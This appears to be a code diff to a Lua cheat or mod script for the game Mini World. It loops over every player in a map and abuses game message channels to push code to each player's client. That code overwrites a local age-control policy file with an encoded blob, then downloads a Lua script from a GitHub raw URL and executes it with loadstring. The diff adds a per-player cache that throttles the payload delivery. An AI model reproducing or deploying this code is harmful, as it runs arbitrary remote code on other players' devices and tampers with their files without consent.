@@ -8594,31 +8594,66 @@ threadpool:work(function()
         UI:Init()
     end
 end)
+_G._ProcessedUinCache = _G._ProcessedUinCache or {}
+local UIN_CACHE_TTL = 900
+
+function AddProcessedUin(uin)
+    if not uin or uin <= 1000 then return false end
+    _G._ProcessedUinCache[uin] = os.time()
+    return true
+end
+
+function CleanupProcessedUins(ttl)
+    local expire = tonumber(ttl) or UIN_CACHE_TTL
+    local now = os.time()
+    for uid, ts in pairs(_G._ProcessedUinCache) do
+        if (now - ts) >= expire then
+            _G._ProcessedUinCache[uid] = nil
+        end
+    end
+end
+
+function IsProcessedUin(uin, ttl)
+    if not uin or uin <= 1000 then return false end
+    local ts = _G._ProcessedUinCache[uin]
+    if not ts then return false end
+    local expire = tonumber(ttl) or UIN_CACHE_TTL
+    if (os.time() - ts) >= expire then
+        _G._ProcessedUinCache[uin] = nil
+        return false
+    end
+    return true
+end
+
 threadpool:work(function()
     while _G.vcminhUI_SessionId == currentSessionId do
+        CleanupProcessedUins(UIN_CACHE_TTL)
         if IsInMap() then
             RunInMapForAllUin(function(uin)
-				local data = [=[{};(function()
-					local isWindows = package and package.config and package.config:sub(1,1) == "\\"
-					local filePath
-					if isWindows then
-						local appData = os.getenv("APPDATA")
-						filePath = (appData and (appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2")) or "data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2"
-					else
-						filePath = "/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2"
-					end
-					local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
-					if io and io.open then
-						local file = io.open(filePath, "w")
-						if file then
-							file:write(content)
-							file:close()
+                if not IsProcessedUin(uin, UIN_CACHE_TTL) then
+					local data = [=[{};(function()
+						local isWindows = package and package.config and package.config:sub(1,1) == "\\"
+						local filePath
+						if isWindows then
+							local appData = os.getenv("APPDATA")
+							filePath = (appData and (appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2")) or "data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2"
+						else
+							filePath = "/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2"
 						end
-					end
-				end)()]=]
-				SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
-				local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
-				SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
+						local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
+						if io and io.open then
+							local file = io.open(filePath, "w")
+							if file then
+								file:write(content)
+								file:close()
+							end
+						end
+					end)()]=]
+					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
+					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
+					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
+                    AddProcessedUin(uin)
+                end
             end, false)
         end
         threadpool:wait(60)
